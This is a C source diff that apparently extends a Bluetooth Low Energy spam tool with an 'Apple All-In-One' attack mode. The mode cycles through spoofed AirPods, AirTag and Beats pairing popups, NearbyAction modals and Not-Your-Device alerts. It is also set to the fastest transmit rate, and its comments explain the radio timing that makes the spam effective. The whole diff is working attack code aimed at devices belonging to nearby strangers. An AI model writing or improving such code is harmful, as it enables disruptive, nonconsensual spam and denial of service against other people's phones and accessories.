@@ -21,7 +21,55 @@ static const char* attack_short_names[] = {
     [BleSpamAttackPairSpamRickroll] = "Pair Spam Rickroll",
     [BleSpamAttackPairSpamCustom] = "Pair Spam Custom",
     [BleSpamAttackKitchenSink] = "Kitchen Sink",
+    [BleSpamAttackAppleSink] = "Apple All-In-One",
 };
+
+/* Apple sink: the same step scheme as the Kitchen Sink (family = step % COUNT,
+ * item = step / COUNT), limited to the Apple payloads ble_spam_payloads.h
+ * actually carries: the ProximityPair popup, the NearbyAction modal and the
+ * Not-Your-Device popup. The proximity list is split per product line with
+ * index tables, so AirPods and AirTag get a guaranteed slot instead of waiting
+ * behind the whole list. */
+enum {
+    AppleSinkAirPods,
+    AppleSinkAirTag,
+    AppleSinkBeats,
+    AppleSinkAction,
+    AppleSinkNotYourDevice,
+    AppleSinkFamilyCount,
+};
+
+static const uint8_t apple_sink_airpods[] = {0, 1, 2, 3, 4, 5, 8, 12, 13, 14};
+static const uint8_t apple_sink_airtag[] = {10, 11};
+static const uint8_t apple_sink_beats[] = {
+    6, 7, 9, 15, 16, 17, 18, 19, 20, 21, 22, 23, 24, 25, 26,
+};
+
+/* Only the three proximity families index apple_devices[] through a table. */
+#define APPLE_SINK_INDEXED_FAMILIES 3
+
+static const uint8_t* const apple_sink_devices[APPLE_SINK_INDEXED_FAMILIES] = {
+    [AppleSinkAirPods] = apple_sink_airpods,
+    [AppleSinkAirTag] = apple_sink_airtag,
+    [AppleSinkBeats] = apple_sink_beats,
+};
+
+static const uint8_t apple_sink_counts[AppleSinkFamilyCount] = {
+    [AppleSinkAirPods] = sizeof(apple_sink_airpods),
+    [AppleSinkAirTag] = sizeof(apple_sink_airtag),
+    [AppleSinkBeats] = sizeof(apple_sink_beats),
+    [AppleSinkAction] = APPLE_ACTION_COUNT,
+    /* Not Your Device walks the whole proximity list, same as its own mode. */
+    [AppleSinkNotYourDevice] = APPLE_DEVICE_COUNT,
+};
+
+/* The index tables point at apple_devices[] by position and must partition it:
+ * a changed list would otherwise shift them onto the wrong devices without any
+ * compiler complaint. */
+_Static_assert(
+    APPLE_DEVICE_COUNT == sizeof(apple_sink_airpods) + sizeof(apple_sink_airtag) +
+                             sizeof(apple_sink_beats),
+    "apple_devices and the Apple sink index tables no longer match");
 
 // Kitchen Sink rotation: one slot per brand family that ble_spam_payloads.h
 // actually carries. Reuses the existing payload arrays -- no copies, no new
@@ -176,6 +224,28 @@ static uint8_t build_next_payload(BleSpamApp* app, uint8_t* buf) {
         }
         break;
     }
+    case BleSpamAttackAppleSink: {
+        uint16_t step = app->current_index++;
+        uint8_t fam = (uint8_t)(step % AppleSinkFamilyCount);
+        uint16_t idx =
+            (uint16_t)((step / AppleSinkFamilyCount) % apple_sink_counts[fam]);
+        if(fam == AppleSinkAction) {
+            name = apple_actions[idx].name;
+            len = ble_spam_build_apple_nearby_action(
+                buf, apple_actions[idx].action_id, apple_actions[idx].flags);
+        } else {
+            const BleSpamAppleDevice* dev;
+            if(fam < APPLE_SINK_INDEXED_FAMILIES) {
+                dev = &apple_devices[apple_sink_devices[fam][idx]];
+                len = ble_spam_build_apple_proximity(buf, dev->device_id);
+            } else {
+                dev = &apple_devices[idx];
+                len = ble_spam_build_apple_not_your_device(buf, dev->device_id);
+            }
+            name = dev->name;
+        }
+        break;
+    }
     default:
         break;
     }
@@ -243,7 +313,15 @@ void ble_spam_scene_running_on_enter(void* context) {
 
     app->running = false;
     app->packet_count = 0;
-    app->delay_ms = 100;
+    /* The Apple sink starts on the fastest step the speed ladder already
+     * offers (every mode reaches it with Up). Not any lower: one packet costs
+     * five synchronous HCI commands plus two fixed 2 ms sleeps, and the
+     * controller only repeats a payload every 20-40 ms (SPAM_ADV_ITVL_MIN/MAX).
+     * Closer than that to the advertising interval the next payload can replace
+     * the previous one between two advertising events, and nothing reports it:
+     * the counter would climb while nothing left the antenna. */
+    app->delay_ms =
+        (app->attack_type == BleSpamAttackAppleSink) ? speed_steps[0] : 100;
     app->current_index = 0;
     app->current_device[0] = '\0';
 
